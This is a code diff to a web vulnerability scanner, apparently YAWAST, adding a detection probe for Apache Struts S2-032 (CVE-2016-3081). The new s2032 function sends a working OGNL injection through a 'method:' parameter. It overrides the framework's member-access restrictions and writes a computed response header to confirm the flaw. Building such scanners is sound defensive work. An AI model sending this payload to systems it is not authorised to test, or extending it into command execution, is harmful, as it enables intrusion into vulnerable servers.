@@ -22,6 +22,7 @@ const (
 	ruleStrutsS2057 = "app.struts.cve-2018-11776"
 	ruleStrutsS2016 = "app.struts.cve-2013-2251"
 	ruleStrutsS2061 = "app.struts.cve-2020-17530"
+	ruleStrutsS2032 = "app.struts.cve-2016-3081"
 
 	// maxStrutsURLs bounds the action URLs tried.
 	maxStrutsURLs = 6
@@ -44,6 +45,10 @@ const (
 //   - S2-016 (CVE-2013-2251; 2.0.0 to 2.3.15): a "redirect:" parameter
 //     prefix on any action evaluates the rest as OGNL. The probe asks an
 //     action for ?redirect:%{a*b}; the redirect goes to the product.
+//   - S2-032 (CVE-2016-3081; 2.3.20 to 2.3.28, with dynamic method
+//     invocation on): a "method:" parameter's name is evaluated as OGNL.
+//     The probe's adds a response header holding the product (its strings
+//     from other parameters: the name can't hold quotes).
 //   - S2-061 (CVE-2020-17530; 2.0.0 to 2.5.25, and S2-059 before it): tag
 //     attributes holding %{param} evaluate the parameter's value again.
 //     The probe sets the site's query parameters (and id) to %{a*b}; the
@@ -52,23 +57,24 @@ const (
 // It runs where the collected pages show Java, on the target and the
 // site's .action and .do URLs (a few; /index.action when the pages name
 // none). Validated on 2.3.30 (S2-045), the 2.3.34 showcase with action
-// chaining (S2-057), 2.3.13's example (S2-016), 2.5.25 (S2-061), and 2.5.26
-// in test/labs/struts.
+// chaining (S2-057), 2.3.13's example (S2-016), 2.3.28 (S2-032), 2.5.25
+// (S2-061), and 2.5.26 in test/labs/struts.
 type Struts struct{}
 
 func (Struts) Meta() engine.Meta {
 	return engine.Meta{
 		ID:   "apps.struts",
-		Name: "Apache Struts 2 OGNL injection (S2-045, S2-057, S2-016, S2-061)",
+		Name: "Apache Struts 2 OGNL injection (S2-045, S2-057, S2-016, S2-032, S2-061)",
 		Description: "On Java sites, sends the target and the site's .action URLs a Content-Type whose OGNL adds a " +
 			"response header holding a product (S2-045), ${a*b} as the namespace of action URLs (S2-057), " +
-			"?redirect:%{a*b} (S2-016), and %{a*b} as query parameters' values (S2-061); the product in the " +
+			"?redirect:%{a*b} (S2-016), a method: parameter adding a header (S2-032), and %{a*b} as query " +
+			"parameters' values (S2-061); the product in the " +
 			"response shows the expression ran. Nothing else runs.",
 		Phase:         engine.PhaseActive,
 		Requires:      []engine.Requirement{stack.Shows(stack.Language, "java")},
 		Intrusiveness: engine.Safe,
 		Tags:          []string{"apps", "struts", "java", "rce", "injection"},
-		Rules:         []string{ruleStrutsS2045, ruleStrutsS2057, ruleStrutsS2016, ruleStrutsS2061},
+		Rules:         []string{ruleStrutsS2045, ruleStrutsS2057, ruleStrutsS2016, ruleStrutsS2032, ruleStrutsS2061},
 	}
 }
 
@@ -128,6 +134,14 @@ func (Struts) Run(ctx context.Context, env *engine.Env) error {
 			break
 		}
 	}
+	for _, u := range actions {
+		if ctx.Err() != nil {
+			return ctx.Err()
+		}
+		if s2032(ctx, env, u) {
+			break
+		}
+	}
 	for _, u := range urls {
 		if ctx.Err() != nil {
 			return ctx.Err()
@@ -161,6 +175,29 @@ func s2016(ctx context.Context, env *engine.Env, u *url.URL) bool {
 	}
 	emitStruts(env, ruleStrutsS2016, ex, &probe, "redirect:", "query", "redirect:"+expr, product,
 		"the redirect went to "+loc+": the redirect: prefix's OGNL computed "+product)
+	return true
+}
+
+// s2032 asks action u for a method: parameter whose OGNL adds a header
+// holding a product.
+func s2032(ctx context.Context, env *engine.Env, u *url.URL) bool {
+	a, b := airflowFactor(), airflowFactor()
+	want := fmt.Sprintf("yawast-%d", a*b)
+	expr := fmt.Sprintf("#_memberAccess=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS,"+
+		"#res=@org.apache.struts2.ServletActionContext@getResponse(),"+
+		"#res.addHeader(#parameters.yh[0],#parameters.yv[0]+(%d*%d)),1?#xx:#request.toString", a, b)
+	probe := *u
+	probe.RawQuery = "method:" + url.QueryEscape(expr) + "&yh=" + strutsHeader + "&yv=yawast-"
+	req, err := http.NewRequestWithContext(ctx, http.MethodGet, probe.String(), nil)
+	if err != nil {
+		return false
+	}
+	ex, err := env.HTTP.Do(req)
+	if err != nil || ex.Response.Header.Get(strutsHeader) != want {
+		return false
+	}
+	emitStruts(env, ruleStrutsS2032, ex, &probe, "method:", "query", "method:"+expr, want,
+		"the response carried "+strutsHeader+": "+want+", which the method: parameter's OGNL computed")
 	return true
 }
 
